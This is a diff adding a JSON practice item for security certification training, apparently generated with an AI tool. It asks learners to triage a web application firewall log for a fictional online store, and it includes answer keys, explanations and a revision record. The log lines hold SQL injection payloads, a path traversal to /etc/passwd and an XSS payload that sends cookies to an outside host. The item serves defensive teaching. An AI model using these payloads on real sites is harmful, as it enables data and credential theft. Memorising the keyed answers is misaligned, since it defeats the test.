@@ -1,0 +1,280 @@
+{
+ "pbq": {
+  "pbq_id": "PBQ-0010",
+  "competency": "log_analysis",
+  "title": "Web application firewall log triage",
+  "objective_ids": [
+   "2.4",
+   "2.3",
+   "4.9",
+   "3.2"
+  ],
+  "concept_ids": [
+   "2.3-C09",
+   "2.3-C10",
+   "2.4-C21",
+   "2.4-C26",
+   "4.9-C02",
+   "3.2-C18"
+  ],
+  "acronym_ids": [
+   "ACR-314",
+   "ACR-272",
+   "ACR-327",
+   "ACR-271",
+   "ACR-105",
+   "ACR-121"
+  ],
+  "difficulty": "medium",
+  "estimated_minutes": 7,
+  "source": "Original Security+ SY0-701 practice PBQ (Claude Code, 2026-11-08); not a CompTIA item",
+  "scenario": "You are reviewing the web application firewall (WAF) log for shop.example.com, an online store, after a spike in alerts. The WAF sits in front of the web servers and records the decoded request, the HTTP status returned by the application, the response size and its own decision (waf=pass or waf=block). Its credential-intelligence feature adds breach_pair=yes when a submitted username and password pair appears in a public breach corpus. Decide what each line represents and which attacks most likely succeeded.",
+  "constraints": [
+   "Times are UTC on 2026-11-06. The excerpt is a representative sample of the period.",
+   "The web servers run Linux. /download is intended to serve only customer invoices stored in /srv/invoices.",
+   "A normal /products page response is 5-7 KB; a normal failed login page is 930 bytes and a successful login redirects (HTTP 302) to /account.",
+   "Between 10:14:00 and 10:14:59 the WAF recorded 1,860 POST /login requests from 412 distinct addresses, each for a different username and each with breach_pair=yes; W07-W09 are a sample of them.",
+   "m.chen is a long-standing customer whose usual address is 198.51.100.61."
+  ],
+  "exhibits": [
+   {
+    "title": "WAF log excerpt (shop.example.com)",
+    "type": "log",
+    "lines": [
+     {
+      "id": "W01",
+      "text": "09:58:11 src=192.0.2.10 \"GET /products?id=1042\" status=200 bytes=6120 waf=pass"
+     },
+     {
+      "id": "W02",
+      "text": "10:02:37 src=203.0.113.77 \"GET /products?id=1042' OR '1'='1\" status=500 bytes=1874 waf=pass"
+     },
+     {
+      "id": "W03",
+      "text": "10:03:05 src=203.0.113.77 \"GET /products?id=-1 UNION/**/SELECT email,password_hash FROM customers--\" status=200 bytes=48912 waf=pass"
+     },
+     {
+      "id": "W04",
+      "text": "10:05:40 src=198.51.100.23 \"GET /search?q=<script>new Image().src='https://203.0.113.9/c?'+document.cookie</script>\" status=403 bytes=512 waf=block rule=xss-script-tag"
+     },
+     {
+      "id": "W05",
+      "text": "10:07:12 src=198.51.100.40 \"GET /download?file=../../../../etc/passwd\" status=200 bytes=2311 waf=pass"
+     },
+     {
+      "id": "W06",
+      "text": "10:07:30 src=192.0.2.55 \"GET /download?file=invoice-2026-1104.pdf\" status=200 bytes=88140 waf=pass session=cust-5521"
+     },
+     {
+      "id": "W07",
+      "text": "10:14:02 src=192.0.2.201 \"POST /login\" user=a.wong status=401 bytes=930 waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W08",
+      "text": "10:14:03 src=192.0.2.188 \"POST /login\" user=r.diaz status=401 bytes=930 waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W09",
+      "text": "10:14:03 src=192.0.2.143 \"POST /login\" user=t.okafor status=302 location=/account waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W10",
+      "text": "10:15:20 src=198.51.100.61 \"POST /login\" user=m.chen status=401 bytes=930 waf=pass breach_pair=no"
+     },
+     {
+      "id": "W11",
+      "text": "10:15:31 src=198.51.100.61 \"POST /login\" user=m.chen status=302 location=/account waf=pass breach_pair=no"
+     },
+     {
+      "id": "W12",
+      "text": "10:16:04 src=192.0.2.10 \"GET /search?q=trail running shoes\" status=200 bytes=7342 waf=pass"
+     }
+    ]
+   }
+  ],
+  "tasks": [
+   {
+    "task_id": "T1",
+    "kind": "match",
+    "points": 5,
+    "prompt": "Classify each listed log line.",
+    "items": [
+     {
+      "id": "W01",
+      "label": "W01: 09:58:11 src=192.0.2.10 \"GET /products?id=1042\" status=200 bytes=6120 waf=pass"
+     },
+     {
+      "id": "W02",
+      "label": "W02: 10:02:37 src=203.0.113.77 \"GET /products?id=1042' OR '1'='1\" status=500 bytes=1874 waf=pass"
+     },
+     {
+      "id": "W03",
+      "label": "W03: 10:03:05 src=203.0.113.77 \"GET /products?id=-1 UNION/**/SELECT email,password_hash FROM customers--\" status=200 bytes=48912 waf=pass"
+     },
+     {
+      "id": "W04",
+      "label": "W04: 10:05:40 src=198.51.100.23 \"GET /search?q=<script>new Image().src='https://203.0.113.9/c?'+document.cookie</script>\" status=403 bytes=512 waf=block rule=xss-script-tag"
+     },
+     {
+      "id": "W05",
+      "label": "W05: 10:07:12 src=198.51.100.40 \"GET /download?file=../../../../etc/passwd\" status=200 bytes=2311 waf=pass"
+     },
+     {
+      "id": "W06",
+      "label": "W06: 10:07:30 src=192.0.2.55 \"GET /download?file=invoice-2026-1104.pdf\" status=200 bytes=88140 waf=pass session=cust-5521"
+     },
+     {
+      "id": "W07",
+      "label": "W07: 10:14:02 src=192.0.2.201 \"POST /login\" user=a.wong status=401 bytes=930 waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W09",
+      "label": "W09: 10:14:03 src=192.0.2.143 \"POST /login\" user=t.okafor status=302 location=/account waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W10",
+      "label": "W10: 10:15:20 src=198.51.100.61 \"POST /login\" user=m.chen status=401 bytes=930 waf=pass breach_pair=no"
+     },
+     {
+      "id": "W12",
+      "label": "W12: 10:16:04 src=192.0.2.10 \"GET /search?q=trail running shoes\" status=200 bytes=7342 waf=pass"
+     }
+    ],
+    "choices": [
+     {
+      "id": "sqli",
+      "label": "SQL injection"
+     },
+     {
+      "id": "xss",
+      "label": "Cross-site scripting (XSS)"
+     },
+     {
+      "id": "traversal",
+      "label": "Directory traversal"
+     },
+     {
+      "id": "stuffing",
+      "label": "Credential stuffing"
+     },
+     {
+      "id": "benign",
+      "label": "Benign / expected activity"
+     }
+    ],
+    "solution": {
+     "W01": "benign",
+     "W02": "sqli",
+     "W03": "sqli",
+     "W04": "xss",
+     "W05": "traversal",
+     "W06": "benign",
+     "W07": "stuffing",
+     "W09": "stuffing",
+     "W10": "benign",
+     "W12": "benign"
+    },
+    "explanations": {
+     "W01": "An ordinary product request with a numeric id and a normal-sized (6 KB) response.",
+     "W02": "The quote and OR '1'='1' tautology try to break out of the SQL query; the HTTP 500 suggests the input reached the database query unescaped and broke it. This is SQL injection probing.",
+     "W03": "A UNION SELECT that pulls email and password_hash from the customers table, with /**/ inline comments used to evade a signature that looks for 'UNION SELECT'. SQL injection.",
+     "W04": "A script tag in the search parameter that would send the victim's session cookie to an attacker host if the page reflected it: cross-site scripting. The WAF blocked it.",
+     "W05": "../ sequences climb out of /srv/invoices to reach /etc/passwd: directory (path) traversal.",
+     "W06": "A logged-in customer downloading an invoice file name inside the intended directory.",
+     "W07": "One of 1,860 logins in a minute from hundreds of addresses, each a different username with a breached username/password pair: credential stuffing (reusing leaked credentials), not spraying one common password.",
+     "W09": "Part of the same stuffing run; this pair worked because the customer reused a breached password.",
+     "W10": "A single failure from the customer's usual address with a pair not in any breach, followed 11 seconds later by a success (W11): a mistyped password.",
+     "W12": "A normal search with ordinary text and a normal-sized response."
+    }
+   },
+   {
+    "task_id": "T2",
+    "kind": "multi_select",
+    "points": 3,
+    "select_count": 3,
+    "prompt": "Select the THREE lines that show an attack most likely obtained data or access and must be escalated as a probable compromise.",
+    "choices": [
+     {
+      "id": "W02",
+      "label": "W02: 10:02:37 src=203.0.113.77 \"GET /products?id=1042' OR '1'='1\" status=500 bytes=1874 waf=pass"
+     },
+     {
+      "id": "W03",
+      "label": "W03: 10:03:05 src=203.0.113.77 \"GET /products?id=-1 UNION/**/SELECT email,password_hash FROM customers--\" status=200 bytes=48912 waf=pass"
+     },
+     {
+      "id": "W04",
+      "label": "W04: 10:05:40 src=198.51.100.23 \"GET /search?q=<script>new Image().src='https://203.0.113.9/c?'+document.cookie</script>\" status=403 bytes=512 waf=block rule=xss-script-tag"
+     },
+     {
+      "id": "W05",
+      "label": "W05: 10:07:12 src=198.51.100.40 \"GET /download?file=../../../../etc/passwd\" status=200 bytes=2311 waf=pass"
+     },
+     {
+      "id": "W07",
+      "label": "W07: 10:14:02 src=192.0.2.201 \"POST /login\" user=a.wong status=401 bytes=930 waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W09",
+      "label": "W09: 10:14:03 src=192.0.2.143 \"POST /login\" user=t.okafor status=302 location=/account waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W10",
+      "label": "W10: 10:15:20 src=198.51.100.61 \"POST /login\" user=m.chen status=401 bytes=930 waf=pass breach_pair=no"
+     }
+    ],
+    "solution": [
+     "W03",
+     "W05",
+     "W09"
+    ],
+    "explanations": {
+     "W02": "SQL injection attempt followed by an application error. This line alone does not establish successful injection or data disclosure: investigate the response body and the application and database logs. Do not classify it as a probable successful compromise from the HTTP 500 alone.",
+     "W03": "HTTP 200 with a 48,912-byte response, about eight times a normal product page, after a UNION SELECT on the customers table: customer emails and password hashes were very likely returned.",
+     "W04": "The WAF blocked the request (waf=block, HTTP 403), so the payload never reached the application.",
+     "W05": "HTTP 200 with a 2,311-byte body for a file outside /srv/invoices: the server most likely returned /etc/passwd, confirming a working traversal flaw.",
+     "W07": "HTTP 401: this breached pair failed, so no access was gained on this line.",
+     "W09": "HTTP 302 to /account means the login succeeded with a breached pair: an account takeover.",
+     "W10": "A legitimate user's typo; the later success is from the user's own address with a non-breached password."
+    }
+   }
+  ],
+  "debrief": "Read web logs field by field: the payload tells you the attack type (quote and tautology or UNION for SQL injection, script tags for XSS, ../ for traversal, many accounts with leaked pairs for credential stuffing), while the status code, response size and the WAF decision tell you whether it worked. An error or a block is an attempt; a 200 with an abnormal size or a 302 into an account is a probable compromise. A single failure followed by success from a known address is normal user behaviour.",
+  "content_review": {
+   "batch": "pbq-c1",
+   "status": "independent_agent_reviewed",
+   "independently_verified": false
+  }
+ },
+ "subskills": {
+  "T1": [
+   "2.3-C09",
+   "2.3-C10",
+   "2.4-C21",
+   "2.4-C26",
+   "4.9-C02"
+  ],
+  "T2": [
+   "4.9-C02",
+   "2.3-C09",
+   "2.4-C26",
+   "3.2-C18"
+  ]
+ },
+ "reason": "Stop treating HTTP 500 as proof of successful injection (ADVP1-02).",
+ "invalidates_prior_evidence": true,
+ "findings": [
+  "ADVP1-02"
+ ],
+ "changes": [
+  {
+   "path": "tasks[T2].explanations.W02",
+   "before": "An HTTP 500 error page of 1.8 KB: the probe shows the parameter is injectable (a vulnerability to fix urgently) but this request returned an error, not data.",
+   "after": "SQL injection attempt followed by an application error. This line alone does not establish successful injection or data disclosure: investigate the response body and the application and database logs. Do not classify it as a probable successful compromise from the HTTP 500 alone.",
+   "finding": "ADVP1-02",
+   "source": "RFC 9110 §15.6.1 (https://www.rfc-editor.org/rfc/rfc9110.html#section-15.6.1)"
+  }
+ ],
+ "probes": [],
+ "probes_note": "No grading probe: the fix changes learner-visible wording/premises only (key unchanged), so no response is graded differently; reference full marks and the gate are still checked."
+}
